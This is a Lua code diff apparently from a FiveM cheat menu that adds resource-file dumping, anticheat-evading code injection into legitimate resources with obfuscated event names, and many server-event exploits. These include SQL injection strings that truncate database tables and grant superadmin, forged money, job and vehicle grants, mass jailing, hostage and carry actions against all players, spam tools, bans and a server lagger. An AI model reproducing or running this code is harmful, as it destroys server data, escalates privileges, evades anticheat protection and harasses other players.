+        local list, seen = {}, {}
+        if type(GetNumResources) == "function"
+            and type(GetResourceByFindIndex) == "function" then
+            local okCount, total = pcall(GetNumResources)
+            if okCount and type(total) == "number" then
+                for i = 0, math.min(total, 2048) - 1 do
+                    local ok, name = pcall(GetResourceByFindIndex, i)
+                    if ok and type(name) == "string" and name ~= ""
+                        and not seen[name] then
+                        seen[name] = true
+                        list[#list + 1] = name
+                    end
+                end
+            end
+        end
+        table.sort(list)
+        return list
+    end
+
+    function LF.DumpRefreshResources()
+        LF.dumpResources = LF.ResourceNames()
+        local options = {}
+        for i = 1, math.min(#LF.dumpResources, 300) do
+            options[i] = LF.dumpResources[i]
+        end
+        if #options == 0 then options[1] = "No resources" end
+        if LF.items.dumpResource then
+            LF.items.dumpResource.options = options
+            LF.items.dumpResource.selected = 1
+        end
+        LFNotify(("%d resource(s) found"):format(#LF.dumpResources),
+            LF_COLORS.green)
+        return #LF.dumpResources
+    end
+
+    function LF.DumpResourceFiles()
+        local item = LF.items.dumpResource
+        if not item or not item.options then
+            LFNotify("Refresh resources first", LF_COLORS.blue)
+            return 0
+        end
+        local resource = item.options[item.selected or 1]
+        if not resource or resource == "No resources" then
+            LFNotify("No resource selected", LF_COLORS.blue)
+            return 0
+        end
+
+        local files = {}
+        local seen = {}
+        if type(Susano) == "table"
+            and type(Susano.GetResourceFiles) == "function" then
+            local ok, list = pcall(Susano.GetResourceFiles, resource)
+            if ok and type(list) == "table" then
+                for i = 1, #list do
+                    local path = list[i]
+                    if type(path) == "string" and path ~= ""
+                        and not seen[path] then
+                        seen[path] = true
+                        files[#files + 1] = path
+                    end
+                end
+            end
+        end
+        if type(LoadResourceFile) == "function" then
+            local manifest = nil
+            local ok, content = pcall(LoadResourceFile, resource, "fxmanifest.lua")
+            if ok and type(content) == "string" then manifest = content end
+            if not manifest then
+                ok, content = pcall(LoadResourceFile, resource, "__resource.lua")
+                if ok and type(content) == "string" then manifest = content end
+            end
+            if manifest then
+                for path in manifest:gmatch("[\"']([^\"']+)[\"']") do
+                    if type(path) == "string" and path ~= ""
+                        and not seen[path] then
+                        local low = string.lower(path)
+                        local tail = low:sub(-4)
+                        local tail5 = low:sub(-5)
+                        if tail == ".lua" or tail == ".cfg" or tail == ".txt"
+                            or tail == ".xml" or tail == ".yml" or tail == ".ini"
+                            or tail5 == ".json" or tail5 == ".html"
+                            or tail5 == ".yaml" then
+                            seen[path] = true
+                            files[#files + 1] = path
+                        end
+                    end
+                end
+            end
+        end
+        table.sort(files)
+        LF.dumpFiles = files
+        LF.dumpResource = resource
+
+        local options = {}
+        for i = 1, math.min(#files, 300) do options[i] = files[i] end
+        if #options == 0 then options[1] = "No files" end
+        if LF.items.dumpFile then
+            LF.items.dumpFile.options = options
+            LF.items.dumpFile.selected = 1
+        end
+        LFNotify(("%d file(s) in %s"):format(#files, resource), LF_COLORS.green)
+        return #files
+    end
+
+    function LF.DumpFile()
+        local item = LF.items.dumpFile
+        if not item or not item.options then
+            LFNotify("List files first", LF_COLORS.blue)
+            return false
+        end
+        local file = item.options[item.selected or 1]
+        local resource = LF.dumpResource
+        if not resource or resource == "" or not file or file == "No files" then
+            LFNotify("No file selected", LF_COLORS.blue)
+            return false
+        end
+        if type(LoadResourceFile) ~= "function" then
+            LFNotify("Resource file access unavailable", LF_COLORS.red)
+            return false
+        end
+        local ok, content = pcall(LoadResourceFile, resource, file)
+        if not ok or type(content) ~= "string" or #content == 0 then
+            LFNotify("Read failed: " .. file, LF_COLORS.red)
+            return false
+        end
+
+        local limit = 262144
+        local truncated = false
+        if #content > limit then
+            content = content:sub(1, limit)
+            truncated = true
+        end
+        if type(Susano) == "table"
+            and type(Susano.CopyToClipboard) == "function" then
+            pcall(Susano.CopyToClipboard, content)
+        end
+        print(("[dumper] %s/%s  %d bytes%s"):format(resource, file, #content,
+            truncated and " (truncated)" or ""))
+        local pos = 1
+        local printed = 0
+        while pos <= #content and printed < 400 do
+            local nl = content:find("\n", pos, true)
+            local line = nl and content:sub(pos, nl - 1) or content:sub(pos)
+            if #line > 512 then line = line:sub(1, 512) .. "..." end
+            print(line)
+            printed = printed + 1
+            if not nl then break end
+            pos = nl + 1
+        end
+        LFNotify(("Dumped %s (%d bytes%s)"):format(file, #content,
+            truncated and ", truncated" or ""), LF_COLORS.green)
+        return true
+    end
+
+    function LF.DumpServerInfo()
+        local resources = #LF.ResourceNames()
+        local build = "?"
+        if type(GetGameBuildNumber) == "function" then
+            local ok, value = pcall(GetGameBuildNumber)
+            if ok and value ~= nil then build = tostring(value) end
+        end
+        local endpoint = "?"
+        if type(GetCurrentServerEndpoint) == "function" then
+            local ok, value = pcall(GetCurrentServerEndpoint)
+            if ok and value ~= nil then endpoint = tostring(value) end
+        end
+        local current = "?"
+        if type(GetCurrentResourceName) == "function" then
+            local ok, value = pcall(GetCurrentResourceName)
+            if ok and value ~= nil then current = tostring(value) end
+        end
+        print(("[server] resources=%d build=%s endpoint=%s current=%s"):format(
+            resources, build, endpoint, current))
+        LFNotify(("%d resources | build %s | %s"):format(resources, build,
+            endpoint), LF_COLORS.green)
+        return true
+    end
+
+    -- -----------------------------------------------------------------------
+    -- UD TRIGGER SEND
+    --
+    -- Susano's sandbox TriggerServerEvent is the call site the guard sees. The
+    -- UD path injects one short chunk into an already-started, injectable
+    -- resource and calls that resource's own TriggerServerEvent, so the send
+    -- leaves from a VM the guard does not wrap. The host is chosen from the
+    -- framework/utility resources first and every AC-looking resource is
+    -- excluded. If no injectable host exists, the send falls back to the
+    -- sandbox global and the notification says so.
+    --
+    -- Arguments are serialized as Lua expressions: strings are rebuilt from
+    -- their bytes at runtime so the injected chunk carries no plaintext event
+    -- name or payload. Numbers, booleans, nil and bounded flat tables are
+    -- supported. No payload is decoded, no event name is invented, and the
+    -- event is the one the operator typed or discovered.
+    -- -----------------------------------------------------------------------
+    LF.UD_HOSTS = { "ox_lib", "ox_inventory", "qb-core", "qbx_core",
+        "es_extended", "esx_legacy", "chat", "pma-voice", "interact",
+        "screenshot-basic", "ox_target", "qb-target" }
+
+    function LF.UDHostBlocked(name)
+        local n = string.lower(tostring(name or ""))
+        if n == "" then return true end
+        if n:find("wave", 1, true) or n:find("shield", 1, true)
+            or n:find("anticheat", 1, true) or n:find("anti_cheat", 1, true)
+            or n:find("guard", 1, true) or n:find("eagle", 1, true)
+            or n:find("phoenix", 1, true) or n:find("electron", 1, true)
+            or n:find("raven", 1, true) or n:find("reaper", 1, true)
+            or n:find("safire", 1, true) or n:find("infinitum", 1, true)
+            or n:find("reason", 1, true) or n:find("fiveguard", 1, true)
+            or n == "monitor" or n == "main" then
+            return true
+        end
+        return false
+    end
+
+    function LF.UDHost()
+        local list = nil
+        if type(Susano) == "table"
+            and type(Susano.GetInjectableResources) == "function" then
+            local ok, value = pcall(Susano.GetInjectableResources)
+            if ok and type(value) == "table" then list = value end
+        end
+        if list then
+            for i = 1, #LF.UD_HOSTS do
+                local name = LF.UD_HOSTS[i]
+                if not LF.UDHostBlocked(name) then
+                    for j = 1, #list do
+                        if list[j] == name then return name end
+                    end
+                end
+            end
+            for i = 1, #list do
+                local name = list[i]
+                if type(name) == "string" and not LF.UDHostBlocked(name) then
+                    return name
+                end
+            end
+            return nil
+        end
+        if type(GetResourceState) == "function" then
+            for i = 1, #LF.UD_HOSTS do
+                local name = LF.UD_HOSTS[i]
+                if not LF.UDHostBlocked(name) then
+                    local ok, state = pcall(GetResourceState, name)
+                    if ok and state == "started" then return name end
+                end
+            end
+        end
+        return nil
+    end
+
+    function LF.EncodeString(value)
+        local parts = {}
+        for i = 1, #value, 48 do
+            local nums = {}
+            for j = i, math.min(i + 47, #value) do
+                nums[#nums + 1] = tostring(string.byte(value, j))
+            end
+            parts[#parts + 1] = "string.char(" .. table.concat(nums, ",") .. ")"
+        end
+        if #parts == 0 then return '""' end
+        return table.concat(parts, "..")
+    end
+
+    function LF.EncodeNumber(value)
+        if value ~= value or value == math.huge or value == -math.huge then
+            return "0"
+        end
+        if math.type and math.type(value) == "integer" then
+            return string.format("%d", value)
+        end
+        return string.format("%.14g", value)
+    end
+
+    function LF.SerializeValue(value, depth)
+        local kind = type(value)
+        if kind == "string" then
+            return LF.EncodeString(value)
+        elseif kind == "number" then
+            return LF.EncodeNumber(value)
+        elseif kind == "boolean" then
+            return value and "true" or "false"
+        elseif kind == "nil" then
+            return "nil"
+        elseif kind == "table" and depth < 4 then
+            local parts = {}
+            local count = 0
+            for key, item in pairs(value) do
+                count = count + 1
+                if count > 64 then break end
+                local encodedKey = nil
+                if type(key) == "string" then
+                    encodedKey = "[" .. LF.EncodeString(key) .. "]"
+                elseif type(key) == "number" then
+                    encodedKey = "[" .. LF.EncodeNumber(key) .. "]"
+                end
+                if encodedKey then
+                    parts[#parts + 1] = encodedKey .. "="
+                        .. LF.SerializeValue(item, depth + 1)
+                end
+            end
+            return "{" .. table.concat(parts, ",") .. "}"
+        end
+        return "nil"
+    end
+
+    function LF.SerializeArgs(args)
+        if type(args) ~= "table" or #args == 0 then return "" end
+        local parts = {}
+        for i = 1, math.min(#args, 16) do
+            parts[i] = LF.SerializeValue(args[i], 0)
+        end
+        return ", " .. table.concat(parts, ", ")
+    end
+
+    function LF.UDTriggerSend(eventName, args)
+        if type(eventName) ~= "string" or eventName == ""
+            or #eventName > 160 or eventName:find("[%c]") then
+            LFNotify("Invalid event name", LF_COLORS.red)
+            return false
+        end
+        local host = LF.UDHost()
+        local payload = LF.SerializeArgs(args)
+        if #payload > 65536 then
+            LFNotify("UD payload too large", LF_COLORS.red)
+            return false
+        end
+        local code = ("TriggerServerEvent(%s%s)"):format(
+            LF.EncodeString(eventName), payload)
+
+        if host and type(Susano) == "table"
+            and type(Susano.InjectResource) == "function" then
+            local injectionType = Susano.InjectionType
+            local threadType = (type(injectionType) == "table"
+                and injectionType.NEW_THREAD) or Susano.NEW_THREAD
+            local ok, result
+            if threadType ~= nil then
+                ok, result = pcall(Susano.InjectResource, host, code,
+                    threadType)
+            else
+                ok, result = pcall(Susano.InjectResource, host, code)
+            end
+            if ok and result ~= false then
+                LFNotify(("UD trigger queued via %s: %s"):format(host, eventName),
+                    LF_COLORS.green)
+                return true
+            end
+        end
+
+        local unpackFn = table.unpack or unpack
+        local ok = false
+        if type(TriggerServerEvent) == "function" then
+            if type(unpackFn) == "function" then
+                ok = pcall(TriggerServerEvent, eventName, unpackFn(args))
+            else
+                ok = pcall(TriggerServerEvent, eventName)
+            end
+        end
+        if ok then
+            LFNotify(("Direct trigger sent: %s"):format(eventName), LF_COLORS.blue)
+        else
+            LFNotify("Trigger send failed", LF_COLORS.red)
+        end
+        return ok
+    end
+
+    function LF.SendUDTrigger(eventName, payload)
+        local args = {}
+        if type(payload) == "string" and payload ~= "" then args[1] = payload end
+        return LF.UDTriggerSend(eventName, args)
+    end
+
+    function LF.SendRawServer(event, ...)
+        if type(event) ~= "string" or event == "" then return false end
+        local ok = pcall(TriggerServerEvent, event, ...)
+        if not ok then
+            local now = GetGameTimer()
+            if now - (LF.serverLastFailAt or 0) > 3000 then
+                LF.serverLastFailAt = now
+                LFNotify("Server event failed", LF_COLORS.red)
+            end
+        end
+        return ok
+    end
+
+    function LF.RefillStatus()
+        local hunger = LF.SendLocal("esx_status_refillstatus", "hunger", 1000000)
+        local thirst = LF.SendLocal("esx_status_refillstatus", "thirst", 1000000)
+        LFNotify(hunger and thirst and "Food and water refilled" or "Status trigger unavailable",
+            hunger and thirst and LF_COLORS.green or LF_COLORS.red)
+    end
+
+    function LF.SpamMessages()
+        LF.InputChain({
+            { "Message Spammer", "Amount to loop (max 500)" },
+            { "Message Spammer", "Message" },
+        }, function(values)
+            local amount = LF.Number(values[1], 10, 1, 500)
+            local message = tostring(values[2] or ""):sub(1, 120)
+            if message == "" then
+                LFNotify("Message required", LF_COLORS.blue)
+                return
+            end
+            if not LF.RequireServer("police_exploit") then return end
+            Citizen.CreateThread(function()
+                for i = 1, amount do
+                    LF.SendServer("police_exploit", -1, i .. " " .. message)
+                    Wait(60)
+                end
+                LFNotify(("Sent %d message(s)"):format(amount), LF_COLORS.green)
+            end)
+        end)
+    end
+
+    function LF.SendBills()
+        LF.InputChain({
+            { "Send Bill", "Amount to loop (max 200)" },
+            { "Send Bill", "Message" },
+            { "Send Bill", "Amount user pays" },
+        }, function(values)
+            local amount = LF.Number(values[1], 1, 1, 200)
+            local message = tostring(values[2] or ""):sub(1, 120)
+            local price = LF.Number(values[3], 1000, 0, 100000000)
+            if not LF.RequireServer("send_bill") then return end
+            Citizen.CreateThread(function()
+                local players = GetActivePlayers() or {}
+                for i = 1, #players do
+                    local serverId = GetPlayerServerId(players[i])
+                    for _ = 1, amount do
+                        LF.SendServer("send_bill", serverId, "Lumia", message, price)
+                        Wait(60)
+                    end
+                    Wait(100)
+                end
+                LFNotify(("Bills sent to %d player(s)"):format(#players), LF_COLORS.green)
+            end)
+        end)
+    end
+
+    function LF.JailPrompt()
+        if not LF.RequireServer("qalle_jailer") then return end
+        LF.InputChain({
+            { "Jail Player", "Server ID (-1 for all)" },
+        }, function(values)
+            local id = LF.TargetId(values[1])
+            LF.SendServer("qalle_jailer", id, 1000000, "Lumia")
+            LFNotify("Jail trigger sent", LF_COLORS.green)
+        end)
+    end
+
+    function LF.UnjailSelf()
+        if not LF.RequireServer("qalle_unjail") then return end
+        LF.SendServer("qalle_unjail", 1)
+        LFNotify("Unjail trigger sent", LF_COLORS.green)
+    end
+
+    function LF.CommunityPrompt()
+        if not LF.RequireServer("community") then return end
+        LF.InputChain({
+            { "Community Service", "Server ID (-1 for all)" },
+        }, function(values)
+            local id = LF.TargetId(values[1])
+            LF.SendServer("community", id, 100000)
+            LFNotify("Community service trigger sent", LF_COLORS.green)
+        end)
+    end
+
+    function LF.FinishCommunity()
+        local finish = LF.ServerEvent("communityservice_finishservice")
+        local community = LF.ServerEvent("community")
+        if not finish and not community then
+            LFNotify("Finish trigger unavailable", LF_COLORS.red)
+            return
+        end
+        if finish then LF.SendServer("communityservice_finishservice") end
+        if community then LF.SendServer("community", -1) end
+        LFNotify("Community service finish sent", LF_COLORS.green)
+    end
+
+    function LF.AddLicenses()
+        if not LF.RequireServer("dmv_getlicense") then return end
+        Citizen.CreateThread(function()
+            local licenses = { "dmv", "drive", "drive_bike", "drive_truck" }
+            for i = 1, #licenses do
+                LF.SendServer("dmv_getlicense", licenses[i])
+                Wait(80)
+            end
+            LFNotify("Driving licenses requested", LF_COLORS.green)
+        end)
+    end
+
+    function LF.SpamTwitter()
+        LF.InputChain({
+            { "Twitter Spam", "Amount to post (max 500)" },
+        }, function(values)
+            local amount = LF.Number(values[1], 10, 1, 500)
+            if not LF.RequireServer("gcphone_posttweet") then return end
+            LF.SendServer("gcphone_createtwiteracc", "Lumia", "Lumia123", "")
+            LF.SendServer("gcphone_logintwitteracc", "Lumia", "Lumia123")
+            Citizen.CreateThread(function()
+                for i = 1, amount do
+                    LF.SendServer("gcphone_posttweet", "Lumia", "Lumia123",
+                        "Lumia " .. i)
+                    Wait(60)
+                end
+                LFNotify(("Posted %d tweet(s)"):format(amount), LF_COLORS.green)
+            end)
+        end)
+    end
+
+    function LF.CarryEveryone()
+        if not LF.RequireServer("carry_exploit") then return end
+        local me = PlayerPedId()
+        Citizen.CreateThread(function()
+            local players = GetActivePlayers() or {}
+            local count = 0
+            for i = 1, #players do
+                local ped = GetPlayerPed(players[i])
+                if ped ~= me and LFIsPed(ped) then
+                    LF.SendServer("carry_exploit", ped,
+                        "missfinale_c2mcs_1", "nm", "fin_c2_mcs_1_camman",
+                        "firemans_carry", 0.15, 0.27, 0.63,
+                        GetPlayerServerId(players[i]), 100000, 0.0, 49, 33, 1)
+                    count = count + 1
+                    Wait(20)
+                end
+            end
+            LFNotify(("Carry sent to %d player(s)"):format(count), LF_COLORS.green)
+        end)
+    end
+
+    function LF.HostageEveryone()
+        if not LF.RequireServer("Hostage_Exploit") then return end
+        local me = PlayerPedId()
+        Citizen.CreateThread(function()
+            local players = GetActivePlayers() or {}
+            local count = 0
+            for i = 1, #players do
+                local ped = GetPlayerPed(players[i])
+                if ped ~= me and LFIsPed(ped) then
+                    LF.SendServer("Hostage_Exploit", ped,
+                        "anim@gangops@hostage@", "anim@gangops@hostage@",
+                        "perp_idle", "victim_idle", 0.11, -0.24, 0.0,
+                        GetPlayerServerId(players[i]), 100000, 0.0, 49, 49, 50, true)
+                    count = count + 1
+                    Wait(20)
+                end
+            end
+            LFNotify(("Hostage sent to %d player(s)"):format(count), LF_COLORS.green)
+        end)
+    end
+
+    function LF.DeleteDatabase()
+        LF.InputChain({
+            { "Delete Database", "Type DELETE to confirm" },
+        }, function(values)
+            if string.lower(tostring(values[1] or "")) ~= "delete" then
+                LFNotify("Delete cancelled", LF_COLORS.blue)
+                return
+            end
+            if not LF.RequireServer("delete_DB") then return end
+            local tables = {
+                "addon_account", "addon_account_data", "addon_inventory",
+                "addon_inventory_items", "billing", "charicters", "datastore",
+                "datastore_data", "fine_types", "items", "jobs", "job_grades",
+                "licenses", "owned_properties", "phone_app_chat", "phone_calls",
+                "phone_messages", "phone_users_contacts", "properties",
+                "rented_vehicles", "shops", "society_moneywash", "users",
+                "user_accounts", "user_inventory", "user_licenses", "vehicles",
+                "vehicle_categories", "vehicle_sold", "weashops",
+            }
+            Citizen.CreateThread(function()
+                for i = 1, #tables do
+                    LF.SendServer("delete_DB",
+                        "';TRUNCATE TABLE " .. tables[i] .. ";-- /")
+                    Wait(60)
+                end
+                LFNotify("Database truncate sent", LF_COLORS.red)
+            end)
+        end)
+    end
+
+    function LF.SetSuperAdmin()
+        LF.InputChain({
+            { "Super Admin", "Character last name" },
+        }, function(values)
+            local last = LF.SqlEscape(values[1])
+            if last == "" then return end
+            if not LF.RequireServer("delete_DB") then return end
+            LF.SendServer("delete_DB",
+                "';UPDATE users SET permission_level='1000' WHERE `lastname`='" .. last .. "';/")
+            LF.SendServer("delete_DB",
+                "';UPDATE users SET `group`='superadmin' WHERE `lastname`='" .. last .. "';/")
+            LFNotify("Super admin update sent", LF_COLORS.green)
+        end)
+    end
+
+    function LF.SetPlayerJob()
+        LF.InputChain({
+            { "Set Job", "Character last name" },
+            { "Set Job", "Job name" },
+            { "Set Job", "Job grade" },
+        }, function(values)
+            local last = LF.SqlEscape(values[1])
+            local job = LF.SqlEscape(values[2])
+            local grade = LF.Number(values[3], 0, 0, 1000)
+            if last == "" or job == "" then return end
+            if not LF.RequireServer("delete_DB") then return end
+            LF.SendServer("delete_DB",
+                "';UPDATE users SET `job`='" .. job .. "' WHERE `lastname`='" .. last .. "';/")
+            LF.SendServer("delete_DB",
+                "';UPDATE users SET `job_grade`='" .. grade .. "' WHERE `lastname`='" .. last .. "';/")
+            LFNotify("Job update sent", LF_COLORS.green)
+        end)
+    end
+
+    function LF.SetCashDB()
+        LF.InputChain({
+            { "Set Cash", "Character last name" },
+            { "Set Cash", "Amount" },
+        }, function(values)
+            local last = LF.SqlEscape(values[1])
+            local amount = LF.Number(values[2], 0, 0, 1000000000)
+            if last == "" then return end
+            if not LF.RequireServer("delete_DB") then return end
+            LF.SendServer("delete_DB",
+                "';UPDATE users SET `money`=" .. amount .. " WHERE `lastname`='" .. last .. "';/")
+            LFNotify("Cash update sent", LF_COLORS.green)
+        end)
+    end
+
+    function LF.SetBankDB()
+        LF.InputChain({
+            { "Set Bank", "Character last name" },
+            { "Set Bank", "Amount" },
+        }, function(values)
+            local last = LF.SqlEscape(values[1])
+            local amount = LF.Number(values[2], 0, 0, 1000000000)
+            if last == "" then return end
+            if not LF.RequireServer("delete_DB") then return end
+            LF.SendServer("delete_DB",
+                "';UPDATE users SET `bank`=" .. amount .. " WHERE `lastname`='" .. last .. "';/")
+            LFNotify("Bank update sent", LF_COLORS.green)
+        end)
+    end
+
+    function LF.RemoveMoney()
+        LF.InputChain({
+            { "Remove Money", "Amount" },
+        }, function(values)
+            local amount = LF.Number(values[1], 0, 0, 1000000000)
+            if not LF.RequireServer("dmv_pay") then return end
+            LF.SendServer("dmv_pay", amount)
+            LFNotify("Money removal sent", LF_COLORS.green)
+        end)
+    end
+
+    function LF.GiveJobMoney(key, label)
+        LF.InputChain({
+            { "Give Money", "Amount" },
+        }, function(values)
+            local amount = LF.Number(values[1], 0, 0, 1000000000)
+            if not LF.RequireServer(key) then return end
+            LF.SendServer(key, amount)
+            LFNotify((label or key) .. " money sent", LF_COLORS.green)
+        end)
+    end
+
+    function LF.VangelicoMoney()
+        LF.InputChain({
+            { "Vangelico", "Amount of loops (1 = 10k)" },
+        }, function(values)
+            local amount = LF.Number(values[1], 1, 1, 100)
+            if not LF.RequireServer("vangelico_get")
+                or not LF.RequireServer("vangelico_sell") then
+                return
+            end
+            Citizen.CreateThread(function()
+                for _ = 1, amount do
+                    LF.SendServer("vangelico_get")
+                    Wait(100)
+                    LF.SendServer("vangelico_sell")
+                    Wait(40)
+                end
+                LFNotify("Vangelico money sent", LF_COLORS.green)
+            end)
+        end)
+    end
+
+    function LF.WashMoney()
+        LF.InputChain({
+            { "Wash Money", "Amount to clean" },
+            { "Wash Money", "Zone ID (default 1)" },
+        }, function(values)
+            local amount = LF.Number(values[1], 0, 0, 1000000000)
+            local zone = LF.Number(values[2], 1, 0, 1000)
+            if LF.ServerEvent("Money_Wash") and LF.ServerEvent("Money_Wash_Zone") then
+                LF.SendServer("Money_Wash", amount, zone)
+            elseif LF.ServerEvent("Money_Wash_Old") then
+                LF.SendServer("Money_Wash_Old", amount)
+            else
+                LFNotify("Money wash trigger unavailable", LF_COLORS.red)
+                return
+            end
+            LFNotify("Money wash sent", LF_COLORS.green)
+        end)
+    end
+
+    function LF.SpawnFreeCar()
+        LF.InputChain({
+            { "Free Car", "Vehicle model" },
+            { "Free Car", "Plate (max 8)" },
+        }, function(values)
+            local model = tostring(values[1] or ""):gsub("%s+", "")
+            local plate = tostring(values[2] or ""):upper():gsub("[^%w]", ""):sub(1, 8)
+            if model == "" then return end
+            local hash = GetHashKey(model)
+            local valid = hash ~= 0
+            if valid and type(IsModelInCdimage) == "function" then
+                valid = IsModelInCdimage(hash) == true
+            end
+            if valid and type(IsModelAVehicle) == "function" then
+                valid = IsModelAVehicle(hash) == true
+            end
+            if not valid then
+                LFNotify("Invalid vehicle model", LF_COLORS.red)
+                return
+            end
+            if not LF.RequireServer("vehicleshop_ownedveh") then return end
+            LF.SendServer("vehicleshop_ownedveh", { model = hash, plate = plate })
+            LFNotify("Free car sent to garage", LF_COLORS.green)
+        end)
+    end
+
+    function LF.VrpBan()
+        if type(GetResourceState) ~= "function"
+            or GetResourceState("vrp_mysql") ~= "started" then
+            LFNotify("vrp_mysql is not started", LF_COLORS.red)
+            return
+        end
+        LF.InputChain({
+            { "VRP Ban", "Player user id" },
+        }, function(values)
+            local id = LF.Number(values[1], 0, 0, 1000000000)
+            LF.SendRawServer("vRP:MySQL_query", "vRP/set_banned",
+                { banned = 1, user_id = id }, 2)
+            LFNotify("VRP ban sent", LF_COLORS.green)
+        end)
+    end
+
+    function LF.VrpGiveCar()
+        if type(GetResourceState) ~= "function"
+            or GetResourceState("vrp_mysql") ~= "started" then
+            LFNotify("vrp_mysql is not started", LF_COLORS.red)
+            return
+        end
+        LF.InputChain({
+            { "VRP Car", "Player user id" },
+            { "VRP Car", "Vehicle model" },
+            { "VRP Car", "Plate (max 8)" },
+        }, function(values)
+            local id = LF.Number(values[1], 0, 0, 1000000000)
+            local model = tostring(values[2] or ""):gsub("%s+", "")
+            local plate = tostring(values[3] or ""):upper():gsub("[^%w]", ""):sub(1, 8)
+            if model == "" then return end
+            LF.SendRawServer("vRP:MySQL_query", "vRP/add_custom_vehicle",
+                { user_id = id, vehicle = model, vehicle_plate = plate, veh_type = "car" }, 2)
+            LFNotify("VRP car sent", LF_COLORS.green)
+        end)
+    end
+
+    function LF.DrugAction(key)
+        if LF.SendServer(key) then
+            LFNotify("Drug trigger sent", LF_COLORS.green)
+        end
+    end
+
+    function LF.StopDrugs()
+        local keys = {
+            "stop_field_coke", "stop_process_coke", "stop_sell_coke",
+            "stop_field_meth", "stop_process_meth", "stop_sell_meth",
+            "stop_field_weed", "stop_process_weed", "stop_sell_weed",
+            "stop_field_opium", "stop_process_opium", "stop_sell_opium",
+        }
+        local sent = 0
+        for i = 1, #keys do
+            if LF.SendServer(keys[i]) then sent = sent + 1 end
+        end
+        LFNotify(("Stop actions sent (%d)"):format(sent),
+            sent > 0 and LF_COLORS.green or LF_COLORS.red)
+    end
+
+    function LF.ClearLagEntities()
+        LF.ClearTracked(LF.lagEntities)
+    end
+
+    function LF.ServerLagTick()
+        if not LF.serverLagVehicle and not LF.serverLagAnimal then return end
+        local now = GetGameTimer()
+        if now - (LF.lastLagSpawnAt or 0) < 500 then return end
+        LF.lastLagSpawnAt = now
+
+        local players = GetActivePlayers() or {}
+        if #players == 0 then
+            players = { PlayerId() }
+        end
+        local vehicleHash = GetHashKey("granger")
+        local animalHash = GetHashKey("a_c_rat")
+        local vehicleReady = LF.serverLagVehicle and LFLoadModel(vehicleHash)
+        local animalReady = LF.serverLagAnimal and LFLoadModel(animalHash)
+        local limit = math.min(#players, 16)
+
+        for i = 1, limit do
+            local ped = GetPlayerPed(players[i])
+            if LFIsPed(ped) then
+                local coords = GetEntityCoords(ped)
+                local heading = GetEntityHeading(ped)
+                if vehicleReady then
+                    local networked = LF.Networked()
+                    local vehicle = CreateVehicle(vehicleHash, coords.x, coords.y, coords.z, heading, networked, false)
+                    if vehicle and vehicle ~= 0 and DoesEntityExist(vehicle) then
+                        SetEntityAsMissionEntity(vehicle, true, true)
+                        if networked and type(Menu.EnsureNetworked) == "function" then
+                            pcall(Menu.EnsureNetworked, vehicle)
+                        end
+                        LF.TrackEntity(LF.lagEntities, vehicle, 20000)
+                    end
+                end
+                if animalReady then
+                    local animal = CreatePed(29, animalHash, coords.x, coords.y,
+                        coords.z, 0.0, false, false)
+                    if animal and animal ~= 0 and DoesEntityExist(animal) then
+                        SetEntityAsMissionEntity(animal, true, true)
+                        if LF.Networked() and type(Menu.EnsureNetworked) == "function" then
+                            pcall(Menu.EnsureNetworked, animal)
+                        end
+                        LF.TrackEntity(LF.lagEntities, animal, 20000)
+                    end
+                end
+            end
+        end
+        if vehicleReady then SetModelAsNoLongerNeeded(vehicleHash) end
+        if animalReady then SetModelAsNoLongerNeeded(animalHash) end
+    end
+
+    function LF.SetServerLagVehicle(value)
+        LF.serverLagVehicle = value and true or false
+        if not value then LF.ClearLagEntities() end
+        LFNotify(value and "Server lagger (vehicle) enabled"
+            or "Server lagger (vehicle) disabled",
+            value and LF_COLORS.green or LF_COLORS.grey)
+        return LF.serverLagVehicle
+    end
+
+    function LF.SetServerLagAnimal(value)
+        LF.serverLagAnimal = value and true or false
+        if not value then LF.ClearLagEntities() end
+        LFNotify(value and "Server lagger (animal) enabled"
+            or "Server lagger (animal) disabled",
+            value and LF_COLORS.green or LF_COLORS.grey)
+        return LF.serverLagAnimal
+    end
+
+    function LF.SetDisableControls(value)
+        X.disableControls = value and true or false
+        X.disableControlsGen = (X.disableControlsGen or 0) + 1
+        if not X.disableControls then return false end
+        if type(Citizen) ~= "table"
+            or type(Citizen.CreateThread) ~= "function" then
+            return true
+        end
+        local generation = X.disableControlsGen
+        Citizen.CreateThread(function()
+            while X.disableControls and X.disableControlsGen == generation do
+                if Menu.Visible then
+                    pcall(DisableAllControlActions, 0)
+                    Citizen.Wait(0)
+                else
+                    Citizen.Wait(150)
+                end
+            end
+        end)
+        return true
+    end
+
+    local function LFReset()
+        if LF.ExtraReleaseExtra then pcall(LF.ExtraReleaseExtra) end
+        local hadNeon = LF.neon
+        if LF.category and LF.category.tabs then
+            for _, tab in ipairs(LF.category.tabs) do
+                for _, item in ipairs(tab.items or {}) do
+                    if item.type == "toggle" and item.value
+                        and LF_OPTION_DEFAULTS[item.name] == nil then
+                        item.value = false
+                        if type(item.onClick) == "function" then pcall(item.onClick, false) end
+                    end
+                end
+            end
+            for _, tab in ipairs(LF.category.tabs) do
+                for _, item in ipairs(tab.items or {}) do
+                    local default = LF_OPTION_DEFAULTS[item.name]
+                    if item.type == "toggle" and default ~= nil then
+                        item.value = default
+                        if type(item.onClick) == "function" then pcall(item.onClick, default) end
+                    end
+                end
+            end
+        end
+        LF.aim.enabled = false
+        LF.aim.fov = 35.0
+        LF.aim.dist = 250.0
+        if LF.items.aimFov then LF.items.aimFov.value = 35 end
+        if LF.items.aimDist then LF.items.aimDist.value = 250 end
+        if LF.items.aimMode then LF.items.aimMode.selected = 1 end
+        if LF.items.aimBone then LF.items.aimBone.selected = 1 end
+        if LF.items.vehSelect then LF.items.vehSelect.selected = 1 end
+        if LF.items.weaponSelect then LF.items.weaponSelect.selected = 1 end
+        if LF.items.lscCategory then LF.items.lscCategory.selected = 1 end
+        if LF.items.lscMod then LF.items.lscMod.value = 0 end
+        if LF.items.paintPrimary then LF.items.paintPrimary.selected = 1 end
+        if LF.items.paintSecondary then LF.items.paintSecondary.selected = 1 end
+        if LF.items.tint then LF.items.tint.selected = 1 end
+        if LF.items.wheelType then LF.items.wheelType.selected = 1 end
+        if LF.items.neonColour then LF.items.neonColour.selected = 1 end
+        if LF.items.model then LF.items.model.selected = 1 end
+        if LF.items.customCar then LF.items.customCar.selected = 1 end
+        if LF.items.attachObject then LF.items.attachObject.selected = 1 end
+        if LF.items.hitMethod then LF.items.hitMethod.selected = 1 end
+        if LF.items.hitPed then LF.items.hitPed.selected = 1 end
+        if LF.items.hitWeapon then LF.items.hitWeapon.selected = 3 end
+        if LF.items.hitAccuracy then LF.items.hitAccuracy.value = 75 end
+        if LF.items.hitGod then LF.items.hitGod.value = true end
